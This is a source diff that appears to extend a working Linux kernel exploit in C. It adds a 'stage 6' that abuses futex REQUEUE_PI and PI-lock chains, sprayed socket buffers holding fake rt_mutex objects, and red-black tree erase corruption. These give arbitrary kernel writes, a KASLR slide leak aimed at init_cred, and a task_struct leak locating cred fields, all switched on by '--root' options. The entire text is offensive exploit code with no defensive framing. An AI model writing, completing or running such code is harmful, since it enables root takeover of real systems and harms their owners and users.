@@ -680,6 +680,10 @@ static void *s3_waiter_fn(void *arg) {
 
 static void *s3_owner_fn(void *arg) {
     (void)arg;
+    /* snapshot the round's futex words at thread start (stage-6 reuses these
+     * globals for later rounds / the carrier phase while old threads park) */
+    uint32_t *p_target = g_s3_ptarget;
+    uint32_t *p_chain = g_s3_pchain;
     pin_cpu(3);
     struct sched_attr_min a;
     memset(&a, 0, sizeof a);
@@ -687,13 +691,13 @@ static void *s3_owner_fn(void *arg) {
     a.sched_policy = 0; /* SCHED_NORMAL */
     a.sched_nice = 0;
     syscall(__NR_sched_setattr, (int)syscall(__NR_gettid), &a, 0);
-    if (futex6(g_s3_ptarget, 6 /*LOCK_PI*/ | FUTEX_PRIVATE_FLAG, 0, NULL, NULL, 0)) {
+    if (futex6(p_target, 6 /*LOCK_PI*/ | FUTEX_PRIVATE_FLAG, 0, NULL, NULL, 0)) {
         printf("[s3] owner LOCK_PI(target) failed errno=%d\n", errno);
         return NULL;
     }
     while (!__atomic_load_n(&g_s3_t_ready, __ATOMIC_ACQUIRE)) usleep(200);
     __atomic_store_n(&g_s3_f_started, 1, __ATOMIC_RELEASE);
-    futex6(g_s3_pchain, 6 /*LOCK_PI*/ | FUTEX_PRIVATE_FLAG, 0, NULL, NULL, 0); /* blocks */
+    futex6(p_chain, 6 /*LOCK_PI*/ | FUTEX_PRIVATE_FLAG, 0, NULL, NULL, 0); /* blocks */
     for (;;) sleep(1);
     return NULL;
 }
@@ -1083,7 +1087,521 @@ static int stage3_oracle(uint64_t S) {
     return found ? 0 : 3;
 }
 
+
+/* ===================== stage 6: write primitives + task leak =====================
+ * Same chain trigger as stage 3, but the stamped waiter's tree fields drive
+ * rb_erase_cached(waiter, &lock->waiters) into one of three write shapes
+ * (see docs: rb_erase_cached @ 0xffffff8009307a68):
+ *
+ *  leaf-zero (right=0,left=0, w0=pc, pc bit0=0 i.e. "red"):
+ *      *(pc+8) = 0 ; no collateral (ret via 7c0c -> tbz w10,#0 -> 7e94)
+ *      needs *(pc+0x10) != waiter (always true for our targets)
+ *  right (right=R!=0,left=0, w0=pc):
+ *      *(pc+8) = R ; *(R) = w0(pc)   (collateral)
+ *  left  (right=0,left=L!=0, w0=PC):
+ *      *(L) = PC ; then *(PC+8 or PC+0x10) = L   (side write near PC)
+ *      (branch picks PC+0x10 only if *(PC+0x10)==waiter; we keep it !=)
+ *
+ * Every round uses its own fake rt_mutex at S+s6_slots[i] (owner=0, ph prio 0,
+ * leftmost=ph).  After the chain the lock tree has ph->rb_right = waiter, so
+ * MSG_PEEK of the S dgram yields the current waiter address E-0x190.
+ * ---------------------------------------------------------------------------- */
+#define S6_NSLOT        7
+static const uint32_t s6_slots[S6_NSLOT] = {
+    0x920u, 0xA80u, 0xB00u, 0xB80u, 0xCA0u, 0xD20u, 0xDA0u
+};
+#define S6_MAGIC_L      0xE30u
+#define S6_MAGIC_R      0xE50u
+#define S6_MAGIC_Z      0xE70u
+#define S6_MAGIC_L_VAL  0x1122334455667788ULL
+#define S6_MAGIC_L2_VAL 0x99AABBCCDDEEFF11ULL
+#define S6_MAGIC_R2_VAL 0x0BADF00DDEADBEEFULL
+#define S6_MAGIC_Z_VAL  0xA5A5A5A55A5A5A5AULL
+#define S6_MAGIC_Z2_VAL 0x123456789ABCDEF0ULL
+/* ctl_table entry "boot_id" @ 0xffffff800a10d8c8, .data field @ +8 */
+#define X27_BOOTID_DATA 0xFFFFFF800A10D8D0ULL
+
+static int g_root_mode = 0;
+static int g_root_leak = 0;
+static uint64_t g_s6_slide = 0;
+static int g_s6_sfd = -1;
+static uint64_t g_s6_last_waiter = 0;
+static uint64_t g_s6_combo_waiter = 0;
+static uint64_t g_s6_task = 0;
+static int g_s6_nrounds = 0;
+static uint32_t g_s6_rw[32][3];
+static uint32_t g_s6_cwait, g_s6_ctarget, g_s6_cchain;
+static volatile int g_s6_carrier_cmd = 0;
+static volatile int g_s6_carrier_done = 0;
+static volatile int g_s6_carrier_err = 0;
+
+static void s6_build_payload(uint8_t *pg, uint64_t S) {
+    s3o_build_payload(pg, S);   /* oracle layout + optional probe lock */
+    for (int i = 0; i < S6_NSLOT; i++)
+        s3_put_lock(pg, S, s6_slots[i], 0, 0);
+    *(uint64_t *)(pg + S6_MAGIC_L) = S6_MAGIC_L_VAL;
+    *(uint64_t *)(pg + S6_MAGIC_L + 8) = S6_MAGIC_L2_VAL;
+    *(uint64_t *)(pg + S6_MAGIC_R) = 0x1111111111111111ULL;
+    *(uint64_t *)(pg + S6_MAGIC_R + 8) = S6_MAGIC_R2_VAL;
+    *(uint64_t *)(pg + S6_MAGIC_Z) = S6_MAGIC_Z_VAL;
+    *(uint64_t *)(pg + S6_MAGIC_Z + 8) = S6_MAGIC_Z2_VAL;
+}
+
+static int s6_peek_fd(int fd, uint8_t *buf) {
+    ssize_t n = recv(fd, buf, SPRAY_LEN, MSG_PEEK | MSG_DONTWAIT);
+    return (n == (ssize_t)SPRAY_LEN) ? 0 : -1;
+}
+
+/* find the burst/spray socket whose skb data is the S page (object 0 of the
+ * order-3 slab).  All payloads carry (RC_MAGIC, S), so discriminate on the
+ * kernel-written word at chk_off != neq. */
+static int s6_find_s_sock(uint64_t S, uint32_t chk_off, uint64_t neq) {
+    uint8_t *buf = malloc(SPRAY_LEN);
+    if (!buf) return -1;
+    int found = -1;
+    for (int pass = 0; pass < 2 && found < 0; pass++) {
+        int ns = pass ? g_spray_socks : g_burst_socks;
+        for (int i = 0; i < ns; i++) {
+            int fd = pass ? g_sv[i][1] : g_bv[i][1];
+            if (s6_peek_fd(fd, buf)) continue;
+            if (*(uint64_t *)(buf + RC_MAGIC_OFF) != RC_MAGIC_VAL) continue;
+            if (*(uint64_t *)(buf + RC_MAGIC_OFF + 8) != S) continue;
+            uint64_t v = *(uint64_t *)(buf + chk_off);
+            if (v == neq) continue;
+            found = fd;
+            printf("[s6] S socket %s[%d] fd=%d chk[%#x]=%#llx\n",
+                   pass ? "spray" : "burst", i, fd, chk_off,
+                   (unsigned long long)v);
+            fflush(stdout);
+            break;
+        }
+    }
+    free(buf);
+    return found;
+}
+
+static int s6_read_bootid(uint8_t raw[16]) {
+    int fd = open("/proc/sys/kernel/random/boot_id", O_RDONLY);
+    if (fd < 0) return -1;
+    char b[128];
+    int n = (int)read(fd, b, sizeof b - 1);
+    close(fd);
+    if (n <= 0) return -1;
+    b[n] = 0;
+    int nib = 0;
+    uint8_t cur = 0;
+    for (int i = 0; i < n && nib < 32; i++) {
+        char c = b[i];
+        int v;
+        if (c == '-' || c == '\n' || c == '\r' || c == ' ') continue;
+        if (c >= '0' && c <= '9') v = c - '0';
+        else if (c >= 'a' && c <= 'f') v = c - 'a' + 10;
+        else if (c >= 'A' && c <= 'F') v = c - 'A' + 10;
+        else return -1;
+        if ((nib & 1) == 0) cur = (uint8_t)(v << 4);
+        else raw[nib >> 1] = (uint8_t)(cur | v);
+        nib++;
+    }
+    return (nib == 32) ? 0 : -1;
+}
+
+static uint64_t s6_le64(const uint8_t *p) {
+    uint64_t v = 0;
+    for (int i = 7; i >= 0; i--) v = (v << 8) | p[i];
+    return v;
+}
+
+/* waiter thread that, after stamping round 0, waits for a carrier command and
+ * then re-enters FUTEX_WAIT_REQUEUE_PI at the same stack depth so the kernel
+ * writes waiter->task = current at the address learned from round 0.  It then
+ * stays asleep (long timeout) so the stack word is not overwritten. */
+static void *s6_combo_waiter_fn(void *arg) {
+    (void)arg;
+    pin_cpu(g_s3_waiter_cpu);
+    uint32_t *pw = g_s3_pwait, *pt = g_s3_ptarget, *pch = g_s3_pchain;
+    int tid = (int)syscall(__NR_gettid);
+    g_s3_t_tid = tid;
+    int fd = socket(AF_INET, SOCK_DGRAM, 0);
+    s3_block_signals();
+    if (futex6(pch, 6 /*LOCK_PI*/ | FUTEX_PRIVATE_FLAG, 0, NULL, NULL, 0)) {
+        printf("[s6c] waiter LOCK_PI(chain) failed errno=%d\n", errno);
+        return NULL;
+    }
+    __atomic_store_n(&g_s3_t_ready, 1, __ATOMIC_RELEASE);
+    while (!__atomic_load_n(&g_s3_f_started, __ATOMIC_ACQUIRE))
+        s3_cpu_relax();
+    struct timespec ts;
+    clock_gettime(CLOCK_MONOTONIC, &ts);
+    ts.tv_sec += 2;
+    __atomic_store_n(&g_s3_t_waiting, 1, __ATOMIC_RELEASE);
+    long wr = futex6(pw, 11 /*WAIT_REQUEUE_PI*/ | FUTEX_PRIVATE_FLAG,
+                     0, &ts, pt, 0);
+    g_s3_wait_ret = (int)wr;
+    g_s3_wait_errno = errno;
+    s3_touch_fpu();
+    s3_touch_fpu();
+    for (int i = 0; i < g_s3_drain_loops; i++) {
+        (void)syscall(__NR_getpid);
+        s3_cpu_relax();
+    }
+    s3_build_stamp(g_s3_lock_addr);
+    setsockopt(fd, 0 /*IPPROTO_IP*/, 43 /*MCAST_BLOCK_SOURCE*/, g_s3_stamp, 0x108);
+    __atomic_store_n(&g_s3_stamped, 1, __ATOMIC_RELEASE);
+    /* round 0 done: spin in userspace until main arms the carrier phase */
+    while (!__atomic_load_n(&g_s6_carrier_cmd, __ATOMIC_ACQUIRE))
+        s3_cpu_relax();
+    /* phase 2: same futex waiter stack slots, no stamp.  EDEADLK rollback
+     * leaves this waiter's task=current in T's stack and T asleep. */
+    uint32_t *pw2 = g_s3_pwait, *pt2 = g_s3_ptarget, *pch2 = g_s3_pchain;
+    if (futex6(pch2, 6 /*LOCK_PI*/ | FUTEX_PRIVATE_FLAG, 0, NULL, NULL, 0))
+        __atomic_store_n(&g_s6_carrier_err, 1, __ATOMIC_RELEASE);
+    __atomic_store_n(&g_s3_t_ready, 1, __ATOMIC_RELEASE);
+    while (!__atomic_load_n(&g_s3_f_started, __ATOMIC_ACQUIRE))
+        s3_cpu_relax();
+    struct timespec ts2;
+    clock_gettime(CLOCK_MONOTONIC, &ts2);
+    ts2.tv_sec += 60;
+    __atomic_store_n(&g_s3_t_waiting, 1, __ATOMIC_RELEASE);
+    long wr2 = futex6(pw2, 11 /*WAIT_REQUEUE_PI*/ | FUTEX_PRIVATE_FLAG,
+                      0, &ts2, pt2, 0);
+    g_s3_wait_ret = (int)wr2;
+    g_s3_wait_errno = errno;
+    /* only reached if the wait woke (60s timeout): avoid any further stack use
+     * that could matter; leak is already done by then */
+    __atomic_store_n(&g_s6_carrier_done, 2, __ATOMIC_RELEASE);
+    for (;;) pause();
+    return NULL;
+}
+
+static int s6_do_round(uint64_t S, uint32_t slot, uint64_t pc, uint64_t right,
+                       uint64_t left, uint64_t task, int combo,
+                       uint64_t *out_waiter) {
+    if (g_s6_nrounds >= 32) return 90;
+    uint32_t *w = g_s6_rw[g_s6_nrounds++];
+    w[0] = w[1] = w[2] = 0;
+    s3_reset_round(&w[0], &w[1], &w[2]);
+    g_s3_lock_addr = S + slot;
+    g_s3_pc = pc;
+    g_s3_right = right;
+    g_s3_left = left;
+    g_s3_task = task;
+    g_s3_prio = 139;
+    pin_cpu(1);
+    pthread_t th_t, th_f, th_g;
+    if (pthread_create(&th_t, NULL, combo ? s6_combo_waiter_fn : s3_waiter_fn, NULL)) {
+        printf("[s6] round: pthread T failed\n");
+        return 91;
+    }
+    for (int i = 0; i < 3000 && !__atomic_load_n(&g_s3_t_ready, __ATOMIC_ACQUIRE); i++)
+        usleep(1000);
+    if (!__atomic_load_n(&g_s3_t_ready, __ATOMIC_ACQUIRE)) {
+        printf("[s6] round: T not ready\n");
+        return 92;
+    }
+    if (pthread_create(&th_f, NULL, s3_owner_fn, NULL)) {
+        printf("[s6] round: pthread F failed\n");
+        return 91;
+    }
+    for (int i = 0; i < 3000 && !__atomic_load_n(&g_s3_f_started, __ATOMIC_ACQUIRE); i++)
+        usleep(1000);
+    if (!__atomic_load_n(&g_s3_f_started, __ATOMIC_ACQUIRE)) {
+        printf("[s6] round: F not started\n");
+        return 92;
+    }
+    for (int i = 0; i < 3000 && !__atomic_load_n(&g_s3_t_waiting, __ATOMIC_ACQUIRE); i++)
+        usleep(1000);
+    usleep(20000);
+    if (pthread_create(&th_g, NULL, s3_trigger_fn, NULL)) {
+        printf("[s6] round: pthread G failed\n");
+        return 91;
+    }
+    errno = 0;
+    long rr = futex6(g_s3_pwait, 12 /*CMP_REQUEUE_PI*/ | FUTEX_PRIVATE_FLAG,
+                     1, (void *)1, g_s3_ptarget, 0);
+    int rre = errno;
+    for (int i = 0; i < 8000 && !__atomic_load_n(&g_s3_stamped, __ATOMIC_ACQUIRE); i++)
+        usleep(1000);
+    if (!__atomic_load_n(&g_s3_stamped, __ATOMIC_ACQUIRE)) {
+        printf("[s6] round: stamp timeout (cmp ret=%ld errno=%d)\n", rr, rre);
+        return 93;
+    }
+    for (int i = 0; i < 3000 && !__atomic_load_n(&g_s3_trig_done, __ATOMIC_ACQUIRE); i++)
+        usleep(1000);
+    if (!__atomic_load_n(&g_s3_trig_done, __ATOMIC_ACQUIRE)) {
+        printf("[s6] round: TRIGGER HANG cmp=%ld/%d\n", rr, rre);
+        fflush(stdout);
+        return 94;
+    }
+    usleep(30000);
+    uint64_t wr = 0;
+    if (g_s6_sfd >= 0) {
+        uint8_t *buf = malloc(SPRAY_LEN);
+        if (buf && s6_peek_fd(g_s6_sfd, buf) == 0)
+            wr = *(uint64_t *)(buf + slot + S3_PH_OFF + 8);
+        free(buf);
+    }
+    g_s6_last_waiter = wr;
+    if (out_waiter) *out_waiter = wr;
+    printf("[s6] round%d slot=%#x pc=%#llx r=%#llx l=%#llx cmp=%ld/%d "
+           "trig=%d/%d waiter=%#llx t=%llums\n",
+           g_s6_nrounds - 1, slot, (unsigned long long)pc,
+           (unsigned long long)right, (unsigned long long)left,
+           rr, rre, g_s3_trig_ret, g_s3_trig_errno,
+           (unsigned long long)wr, (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    if (!combo) {
+        __atomic_store_n(&g_s3_park, 1, __ATOMIC_RELEASE);
+        usleep(50000);
+    }
+    return 0;
+}
+
+static int s6_oracle(uint64_t S) {
+    uint8_t *buf = malloc(SPRAY_LEN);
+    if (!buf) return 1;
+    g_s6_sfd = -1;
+    pin_cpu(1);
+    if (g_verify_s) {
+        int rc = s6_do_round(S, S3_LOCK0, S + S3_P_OFF, 0, 0, 0, 0, NULL);
+        if (rc) { free(buf); return rc; }
+        g_s6_sfd = s6_find_s_sock(S, S3_LOCK0 + S3_PH_OFF + 8, 0);
+        if (g_s6_sfd < 0) {
+            printf("[s6] PROBE_FAIL: no socket shows ph->rb_right write\n");
+            fflush(stdout);
+            free(buf);
+            return 4;
+        }
+        printf("[s6] PROBE_OK sfd=%d waiter=%#llx t=%llums\n", g_s6_sfd,
+               (unsigned long long)g_s6_last_waiter,
+               (unsigned long long)(now_ms() - g_t0));
+        fflush(stdout);
+    }
+    int rc = s6_do_round(S, S3O_OLOCK_OFF, S + S3_P_OFF, 0, 0,
+                         S + S3O_OWNER_OFF, 0, NULL);
+    if (rc) { free(buf); return rc; }
+    if (g_s6_sfd < 0) {
+        g_s6_sfd = s6_find_s_sock(S, X27_TASK_SCHED_CLASS_OFF,
+                                  S + S3O_OLDCLS_OFF);
+        if (g_s6_sfd < 0) {
+            printf("[s6] FAIL: S socket not found after oracle\n");
+            free(buf);
+            return 5;
+        }
+    }
+    if (s6_peek_fd(g_s6_sfd, buf)) {
+        printf("[s6] peek S failed\n");
+        free(buf);
+        return 5;
+    }
+    uint64_t cls = *(uint64_t *)(buf + S3O_OWNER_OFF + X27_TASK_SCHED_CLASS_OFF);
+    uint64_t slide = cls - X27_RT_SCHED_CLASS;
+    int aligned = ((slide & (X27_KASLR_SLIDE_ALIGN - 1)) == 0);
+    printf("[s6] oracle cls=%#llx link=%#llx slide=%#llx 2M=%d\n",
+           (unsigned long long)cls, (unsigned long long)X27_RT_SCHED_CLASS,
+           (unsigned long long)slide, aligned);
+    if (!(cls > 0xFFFFFF8000000000ULL && aligned && slide <= 0x1fffe00000ULL)) {
+        printf("[s6] ORACLE_FAIL\n");
+        fflush(stdout);
+        free(buf);
+        return 3;
+    }
+    g_s6_slide = slide;
+    printf("[s6] SLIDE_OK slide=%#llx init_cred=%#llx bootid_data=%#llx t=%llums\n",
+           (unsigned long long)slide,
+           (unsigned long long)(X27_INIT_CRED + slide),
+           (unsigned long long)(X27_BOOTID_DATA + slide),
+           (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    free(buf);
+    return 0;
+}
+
+static int s6_test_writes(uint64_t S, int combo0) {
+    uint8_t *buf = malloc(SPRAY_LEN);
+    if (!buf) return 1;
+    uint64_t bid = X27_BOOTID_DATA + g_s6_slide;
+    int rc, ok = 0;
+    /* ---- test L: left variant  *(L=bid) = PC   (side write at PC+8 = L) ---- */
+    uint64_t pcL = S + S6_MAGIC_L;
+    uint64_t w0 = 0;
+    rc = s6_do_round(S, s6_slots[0], pcL, 0, bid, 0, combo0, &w0);
+    if (rc) { free(buf); return rc; }
+    if (combo0) g_s6_combo_waiter = w0;
+    uint8_t raw[16];
+    if (s6_read_bootid(raw)) { printf("[s6] TEST_L read bootid failed\n"); }
+    else {
+        uint64_t r0 = s6_le64(raw), r1 = s6_le64(raw + 8);
+        printf("[s6] TEST_L boot_id: [0]=%#llx [1]=%#llx (want mag=%#llx, "
+               "side=%#llx) -> %s\n",
+               (unsigned long long)r0, (unsigned long long)r1,
+               (unsigned long long)S6_MAGIC_L_VAL, (unsigned long long)bid,
+               (r0 == S6_MAGIC_L_VAL && r1 == bid) ? "OK" : "MISMATCH");
+        if (r0 == S6_MAGIC_L_VAL && r1 == bid) ok |= 1;
+    }
+    fflush(stdout);
+    /* ---- test R: right variant  *(bid) = R=A2 ; *(A2) = pc=bid-8 ---- */
+    uint64_t A2 = S + S6_MAGIC_R;
+    rc = s6_do_round(S, s6_slots[1], bid - 8, A2, 0, 0, 0, NULL);
+    if (rc) { free(buf); return rc; }
+    if (s6_read_bootid(raw)) { printf("[s6] TEST_R read bootid failed\n"); }
+    else {
+        uint64_t r0 = s6_le64(raw), r1 = s6_le64(raw + 8);
+        printf("[s6] TEST_R boot_id: [0]=%#llx [1]=%#llx (want pc=%#llx, "
+               "orig+8=%#llx) -> %s\n",
+               (unsigned long long)r0, (unsigned long long)r1,
+               (unsigned long long)(bid - 8),
+               (unsigned long long)S6_MAGIC_R2_VAL,
+               (r0 == bid - 8 && r1 == S6_MAGIC_R2_VAL) ? "OK" : "MISMATCH");
+        if (r0 == bid - 8 && r1 == S6_MAGIC_R2_VAL) ok |= 2;
+    }
+    fflush(stdout);
+    /* ---- test Z: leaf-zero  *(S+S6_MAGIC_Z) = 0 ---- */
+    uint64_t zt = S + S6_MAGIC_Z;
+    rc = s6_do_round(S, s6_slots[2], zt - 8, 0, 0, 0, 0, NULL);
+    if (rc) { free(buf); return rc; }
+    if (s6_peek_fd(g_s6_sfd, buf)) { printf("[s6] TEST_Z peek failed\n"); }
+    else {
+        uint64_t zv = *(uint64_t *)(buf + S6_MAGIC_Z);
+        uint64_t z2 = *(uint64_t *)(buf + S6_MAGIC_Z + 8);
+        printf("[s6] TEST_Z S[%#x]=%#llx (want 0), neighbour=%#llx -> %s\n",
+               S6_MAGIC_Z, (unsigned long long)zv, (unsigned long long)z2,
+               (zv == 0) ? "OK" : "MISMATCH");
+        if (zv == 0) ok |= 4;
+    }
+    fflush(stdout);
+    printf("[s6] WRITE_TESTS mask=%d (%s)\n", ok,
+           ok == 7 ? "ALL_OK" : "PARTIAL");
+    fflush(stdout);
+    free(buf);
+    return ok == 7 ? 0 : 6;
+}
+
+static int s6_task_leak(uint64_t S, uint64_t combo_waiter) {
+    if (!combo_waiter) {
+        printf("[s6l] no combo waiter address\n");
+        return 1;
+    }
+    uint64_t slotB = combo_waiter + 0x30;    /* waiter->task (current) */
+    uint64_t bid = X27_BOOTID_DATA + g_s6_slide;
+    printf("[s6l] carrier: round0 waiter=%#llx task_slot=%#llx bid=%#llx t=%llums\n",
+           (unsigned long long)combo_waiter, (unsigned long long)slotB,
+           (unsigned long long)bid, (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    g_s6_cwait = g_s6_ctarget = g_s6_cchain = 0;
+    g_s3_pwait = &g_s6_cwait;
+    g_s3_ptarget = &g_s6_ctarget;
+    g_s3_pchain = &g_s6_cchain;
+    g_s3_t_ready = 0;
+    g_s3_f_started = 0;
+    g_s3_t_waiting = 0;
+    g_s3_stamped = 1;      /* trigger thread not used in carrier phase */
+    __atomic_store_n(&g_s6_carrier_done, 0, __ATOMIC_RELEASE);
+    __atomic_store_n(&g_s6_carrier_err, 0, __ATOMIC_RELEASE);
+    __atomic_store_n(&g_s6_carrier_cmd, 0, __ATOMIC_RELEASE);
+    pthread_t th_f2;
+    if (pthread_create(&th_f2, NULL, s3_owner_fn, NULL)) {
+        printf("[s6l] pthread F2 failed\n");
+        return 2;
+    }
+    usleep(20000);
+    __atomic_store_n(&g_s6_carrier_cmd, 1, __ATOMIC_RELEASE);
+    int i;
+    for (i = 0; i < 3000 && !__atomic_load_n(&g_s3_t_ready, __ATOMIC_ACQUIRE); i++)
+        usleep(1000);
+    if (!__atomic_load_n(&g_s3_t_ready, __ATOMIC_ACQUIRE)) {
+        printf("[s6l] carrier T not ready\n");
+        return 3;
+    }
+    for (i = 0; i < 3000 && !__atomic_load_n(&g_s3_f_started, __ATOMIC_ACQUIRE); i++)
+        usleep(1000);
+    if (!__atomic_load_n(&g_s3_f_started, __ATOMIC_ACQUIRE)) {
+        printf("[s6l] carrier F2 not started\n");
+        return 3;
+    }
+    for (i = 0; i < 3000 && !__atomic_load_n(&g_s3_t_waiting, __ATOMIC_ACQUIRE); i++)
+        usleep(1000);
+    if (!__atomic_load_n(&g_s3_t_waiting, __ATOMIC_ACQUIRE)) {
+        printf("[s6l] carrier T not waiting\n");
+        return 3;
+    }
+    usleep(20000);
+    errno = 0;
+    long rr = futex6(&g_s6_cwait, 12 /*CMP_REQUEUE_PI*/ | FUTEX_PRIVATE_FLAG,
+                     1, (void *)1, &g_s6_ctarget, 0);
+    int rre = errno;
+    printf("[s6l] carrier CMP ret=%ld errno=%d err=%d done=%d t=%llums\n",
+           rr, rre, __atomic_load_n(&g_s6_carrier_err, __ATOMIC_ACQUIRE),
+           __atomic_load_n(&g_s6_carrier_done, __ATOMIC_ACQUIRE),
+           (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    usleep(20000);
+    /* left-variant round: *(boot_id.data) = slotB, side write at slotB+8 */
+    int rc = s6_do_round(S, s6_slots[3], slotB, 0, bid, 0, 0, NULL);
+    if (rc) {
+        printf("[s6l] leak round failed rc=%d\n", rc);
+        return rc;
+    }
+    uint8_t raw[16];
+    if (s6_read_bootid(raw)) {
+        printf("[s6l] read boot_id failed\n");
+        return 4;
+    }
+    uint64_t task = s6_le64(raw);
+    uint64_t hi = s6_le64(raw + 8);
+    printf("[s6l] boot_id raw: task=%#llx side=%#llx (want side=%#llx)\n",
+           (unsigned long long)task, (unsigned long long)hi,
+           (unsigned long long)bid);
+    if (!(task > 0xFFFFFF8000000000ULL)) {
+        printf("[s6l] TASK_LEAK_FAIL (not a kernel pointer)\n");
+        fflush(stdout);
+        return 5;
+    }
+    g_s6_task = task;
+    printf("[s6l] TASK_LEAK_OK task=%#llx cred=%#llx real_cred=%#llx "
+           "carrier_done=%d t=%llums\n",
+           (unsigned long long)task,
+           (unsigned long long)(task + X27_TASK_CRED_OFF),
+           (unsigned long long)(task + X27_TASK_REAL_CRED_OFF),
+           __atomic_load_n(&g_s6_carrier_done, __ATOMIC_ACQUIRE),
+           (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    return 0;
+}
+
+static int stage6_root(uint64_t S) {
+    printf("[s6] start S=%#llx verify=%d leak=%d t=%llums\n",
+           (unsigned long long)S, g_verify_s, g_root_leak,
+           (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    int rc = s6_oracle(S);
+    if (rc) {
+        printf("[s6] oracle failed rc=%d\n", rc);
+        fflush(stdout);
+        return rc;
+    }
+    rc = s6_test_writes(S, g_root_leak ? 1 : 0);
+    if (rc) {
+        printf("[s6] write tests failed rc=%d\n", rc);
+        fflush(stdout);
+        return rc;
+    }
+    printf("[s6] WRITE_PRIM_OK slide=%#llx t=%llums\n",
+           (unsigned long long)g_s6_slide,
+           (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    if (g_root_leak) {
+        rc = s6_task_leak(S, g_s6_combo_waiter);
+        printf("[s6] task leak rc=%d task=%#llx t=%llums\n", rc,
+               (unsigned long long)g_s6_task,
+               (unsigned long long)(now_ms() - g_t0));
+        fflush(stdout);
+        if (rc) return rc;
+    }
+    return 0;
+}
+
 static void build_payload(uint8_t *pg, uint64_t S) {
+    if (g_root_mode) { s6_build_payload(pg, S); return; }
     if (g_marker) { s3_build_payload(pg, S); return; }
     if (g_oracle) { s3o_build_payload(pg, S); return; }
     memset(pg, 0, SPRAY_LEN);
@@ -1728,6 +2246,8 @@ int main(int argc, char **argv) {
         else if (!strcmp(argv[i], "--drain-recheck")) g_drain_recheck = 1;
         else if (!strcmp(argv[i], "--marker")) g_marker = 1;
         else if (!strcmp(argv[i], "--oracle")) g_oracle = 1;
+        else if (!strcmp(argv[i], "--root")) g_root_mode = 1;
+        else if (!strcmp(argv[i], "--root-leak")) { g_root_mode = 1; g_root_leak = 1; }
         else if (!strcmp(argv[i], "--oracle-mode") && i + 1 < argc) g_oracle_mode = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--trig-delay") && i + 1 < argc) g_trig_delay_ms = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--waiter-cpu") && i + 1 < argc) g_s3_waiter_cpu = atoi(argv[++i]);
@@ -2107,6 +2627,20 @@ after_wave2:
         if (g_do_peek) peek_scan(S);
     }
 after_burst:
+
+    /* ---- stage 6: oracle + write-primitive tests (+ task leak) ---------- */
+    if (g_root_mode) {
+        int rc = stage6_root(S);
+        printf("[s6] root rc=%d t=%llums\n", rc,
+               (unsigned long long)(now_ms() - g_t0));
+        fflush(stdout);
+        if (g_hold) {
+            printf("[s6] holding (pause); reboot to recover\n");
+            fflush(stdout);
+            for (;;) pause();
+        }
+        return rc;
+    }
 
     /* ---- 7a2. stage 3 marker: stamp/trigger walk -> kernel write into S --- */
     if (g_oracle) {
